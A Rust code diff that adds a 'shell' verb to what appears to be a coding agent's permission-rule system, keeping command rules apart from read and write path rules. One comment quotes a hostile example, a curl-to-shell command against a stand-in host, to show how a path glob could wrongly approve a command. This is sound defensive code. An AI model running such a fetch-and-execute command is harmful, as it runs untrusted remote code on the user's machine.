@@ -64,12 +64,68 @@
 use std::path::Path;
 
 /// The action kind a rule is about, when the user named one.
-#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+///
+/// A rule's verb is the bound on its blast radius (gh #630): `read` admits
+/// reads, `write` admits writes, and `shell` admits commands - and nothing else,
+/// in either direction. A command is never admitted by a path verb, because a
+/// path-shaped glob matches command *text* (`curl evil | sh # a.py` ends in
+/// `a.py`) and that is a privilege escalation, not an approval.
+#[derive(
+    Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord, Hash, serde::Serialize, serde::Deserialize,
+)]
+#[serde(rename_all = "lowercase")]
 pub enum RuleVerb {
     /// `read <path>`: matches [`crate::Action::ReadPath`].
     Read,
     /// `write <path>`: matches [`crate::Action::WritePath`].
     Write,
+    /// `shell <glob>`: matches [`crate::Action::Shell`].
+    Shell,
+}
+
+impl RuleVerb {
+    /// The word the user types and the interface shows.
+    #[must_use]
+    pub fn word(self) -> &'static str {
+        match self {
+            RuleVerb::Read => "read",
+            RuleVerb::Write => "write",
+            RuleVerb::Shell => "shell",
+        }
+    }
+
+    /// The verb an approval of an action of `kind` is recorded with.
+    ///
+    /// `None` for `Net`: a host grant lives in ADR-0022's own vocabulary and is
+    /// never a shell or path rule.
+    #[must_use]
+    pub fn for_action(kind: crate::ActionKind) -> Option<RuleVerb> {
+        match kind {
+            crate::ActionKind::ReadPath => Some(RuleVerb::Read),
+            crate::ActionKind::WritePath => Some(RuleVerb::Write),
+            crate::ActionKind::Shell => Some(RuleVerb::Shell),
+            crate::ActionKind::Net => None,
+        }
+    }
+
+    /// Whether a rule written with this verb is about actions of `kind`.
+    ///
+    /// One table, one place: the compound matcher and the docs both read this.
+    #[must_use]
+    pub fn admits(self, kind: crate::ActionKind) -> bool {
+        matches!(
+            (self, kind),
+            (RuleVerb::Read, crate::ActionKind::ReadPath)
+                | (RuleVerb::Write, crate::ActionKind::WritePath)
+                | (RuleVerb::Shell, crate::ActionKind::Shell)
+        )
+    }
+}
+
+impl std::fmt::Display for RuleVerb {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        f.write_str(self.word())
+    }
 }
 
 /// What a compiled rule is about, for the confirmation line and the docs.
@@ -104,16 +160,19 @@ impl std::fmt::Display for RuleRejection {
                  or a bare glob such as `/permissions deny git push*` (verbs: read, \
                  write)"
             ),
-            RuleRejection::EmptyPattern(verb) => {
-                let verb = match verb {
-                    RuleVerb::Read => "read",
-                    RuleVerb::Write => "write",
-                };
-                write!(
+            RuleRejection::EmptyPattern(verb) => match verb {
+                // A `shell` rule is about a command, not a path, and saying
+                // "path" to someone who typed `deny shell` is the jargon the
+                // copy rule exists to keep out.
+                RuleVerb::Shell => write!(
+                    f,
+                    "`shell` needs a command pattern: `/permissions deny shell <glob>`"
+                ),
+                _ => write!(
                     f,
                     "`{verb}` needs a path: `/permissions deny {verb} <path>`"
-                )
-            }
+                ),
+            },
             RuleRejection::MatchesEverything(pattern) => write!(
                 f,
                 "`{pattern}` matches every file; name something, e.g. \
@@ -127,7 +186,11 @@ impl std::error::Error for RuleRejection {}
 
 /// Words that name an action kind. Kept as one list so the parser, the docs and
 /// the refusal message cannot drift apart.
-pub const VERBS: &[(&str, RuleVerb)] = &[("read", RuleVerb::Read), ("write", RuleVerb::Write)];
+pub const VERBS: &[(&str, RuleVerb)] = &[
+    ("read", RuleVerb::Read),
+    ("write", RuleVerb::Write),
+    ("shell", RuleVerb::Shell),
+];
 
 /// The verb `word` is one slip away from, if any.
 ///
@@ -260,7 +323,23 @@ pub fn compile(typed: &str, project_dir: &Path) -> Result<CompiledRule, RuleReje
     if rest.is_empty() {
         return Err(RuleRejection::EmptyPattern(*verb));
     }
-    let pattern = compile_path(rest, project_dir, *verb)?;
+    // A `shell` rule matches a command string, not a path: anchoring it with the
+    // `*` that spans a directory would be nonsense (`*git push*` would also
+    // match `echo git push`), and a leading `*` the user wrote stays theirs. So
+    // the pattern is the rest as typed, with the same "not everything" refusal.
+    let pattern = match verb {
+        RuleVerb::Shell => {
+            let rest = rest.trim();
+            if rest
+                .chars()
+                .all(|c| c == '*' || c == '?' || c.is_whitespace())
+            {
+                return Err(RuleRejection::MatchesEverything(rest.to_string()));
+            }
+            rest.to_string()
+        }
+        RuleVerb::Read | RuleVerb::Write => compile_path(rest, project_dir, *verb)?,
+    };
     Ok(CompiledRule {
         verb: Some(*verb),
         pattern,
